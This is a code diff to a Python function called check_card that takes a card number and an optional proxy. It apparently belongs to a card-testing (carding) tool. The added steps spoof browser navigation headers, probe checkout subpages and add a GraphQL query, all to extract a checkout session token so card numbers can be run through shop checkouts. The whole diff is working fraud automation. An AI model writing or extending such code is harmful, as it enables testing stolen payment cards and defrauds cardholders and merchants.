@@ -213,6 +213,60 @@ async def check_card(cc, proxy_str=None):
                 curl_jar = s.cookies
                 session_token = extract_session_token(r3.text)
 
+            # ── Step 5b: force text/html Accept on bare URL — edge_redirect stores ──
+            # auto_redirect=false&edge_redirect=true bounce pages serve no token.
+            # A second hit to the bare URL with explicit text/html triggers full SSR.
+            if not session_token and "/checkouts/cn/" in checkout_url_final:
+                bare_url = checkout_url_final.split("?")[0]
+                for referer in [checkout_url_final, f"{SHOP_BASE}/checkout"]:
+                    try:
+                        r5b = await s.get(
+                            bare_url,
+                            headers={
+                                **HEADERS_BASE,
+                                "Accept":         "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                                "Referer":        referer,
+                                "Sec-Fetch-Dest": "document",
+                                "Sec-Fetch-Mode": "navigate",
+                                "Sec-Fetch-Site": "same-origin",
+                                "Cache-Control":  "no-cache",
+                                "Pragma":         "no-cache",
+                            },
+                            allow_redirects=True,
+                        )
+                        checkout_url_final = str(r5b.url)
+                        curl_jar = s.cookies
+                        session_token = extract_session_token(r5b.text)
+                        if session_token:
+                            break
+                    except Exception:
+                        pass
+
+            # ── Step 5c: hit /information directly off bare checkout base ─────────
+            # Some edge stores only embed sessionToken on the information subpage.
+            if not session_token and "/checkouts/cn/" in checkout_url_final:
+                bare_base = checkout_url_final.split("?")[0].rstrip("/")
+                for subpage in ["/information", "/contact-information"]:
+                    try:
+                        r5c = await s.get(
+                            f"{bare_base}{subpage}",
+                            headers={
+                                **HEADERS_BASE,
+                                "Accept":         "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                                "Referer":        checkout_url_final,
+                                "Sec-Fetch-Dest": "document",
+                                "Sec-Fetch-Mode": "navigate",
+                                "Sec-Fetch-Site": "same-origin",
+                            },
+                            allow_redirects=True,
+                        )
+                        curl_jar = s.cookies
+                        session_token = extract_session_token(r5c.text)
+                        if session_token:
+                            break
+                    except Exception:
+                        pass
+
             # ── Step 6: GQL session query using checkout cookies ──────────────
             if not session_token:
                 for gql_query in [
@@ -220,6 +274,8 @@ async def check_card(cc, proxy_str=None):
                     '{"query":"{ session { sessionToken } }"}',
                     # Query 2: checkout session init that the JS normally fires
                     '{"query":"query CheckoutSession { checkout { sessionToken } }"}',
+                    # Query 3: edge_redirect store variant — buyer identity session
+                    '{"query":"query { buyerIdentity { sessionToken } }"}',
                 ]:
                     try:
                         r_gql = await s.post(
